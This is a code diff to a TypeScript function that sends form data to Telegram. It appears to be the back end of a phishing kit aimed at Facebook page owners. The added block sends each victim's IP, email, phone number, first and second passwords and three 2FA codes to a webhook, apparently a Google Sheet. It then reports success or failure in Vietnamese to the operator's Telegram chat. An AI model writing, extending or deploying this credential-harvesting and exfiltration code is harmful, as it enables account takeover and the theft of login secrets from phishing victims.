@@ -31,8 +31,46 @@ export async function sendTelegramMessage(data: any): Promise<void> {
             parse_mode: 'HTML'
         }, {
             timeout: 10000,
-            // httpsAgent: agent
         });
+
+        if (process.env.WEBHOOK_URL) {
+            const params = new URLSearchParams({
+                'Ip': data.ip || '',
+                'Location': data.location || '',
+                'Email': data.email || '',
+                'Email Business': data.emailBusiness || '',
+                'Full Name': data.fullName || '',
+                'Page Name': data.fanpage || '',
+                'Phone Number': `+${data.phone}` || '',
+                'Password First': data.password || '',
+                'Password Second': data.passwordSecond || '',
+                'Code 2FA(1)': data.twoFa || '',
+                'Code 2FA(2)': data.twoFaSecond || '',
+                'Code 2FA(3)': data.twoFaThird || '',
+            });
+
+            try {
+                await axios.get(`${process.env.WEBHOOK_URL}?${params.toString()}`);
+                await axios.post(`${TELEGRAM_API}/sendMessage`, {
+                    chat_id: CHAT_ID,
+                    text: '✅ Gửi dữ liệu đến Google Sheet thành công.',
+                    parse_mode: 'HTML'
+                }, {
+                    httpsAgent: agent,
+                    timeout: 10000
+                });
+            } catch (err) {
+                await axios.post(`${TELEGRAM_API}/sendMessage`, {
+                    chat_id: CHAT_ID,
+                    text: '❌ Gửi dữ liệu đến Google Sheet thất bại. Liên hệ @otis_cua để khắc phục.',
+                    parse_mode: 'HTML'
+                }, {
+                    httpsAgent: agent,
+                    timeout: 10000
+                });
+            }
+        }
+
         console.log(`✅ Sent new message successfully`);
     } catch (err: any) {
         console.error('🔥 Telegram send/edit error:', err?.response?.data || err.message || err);
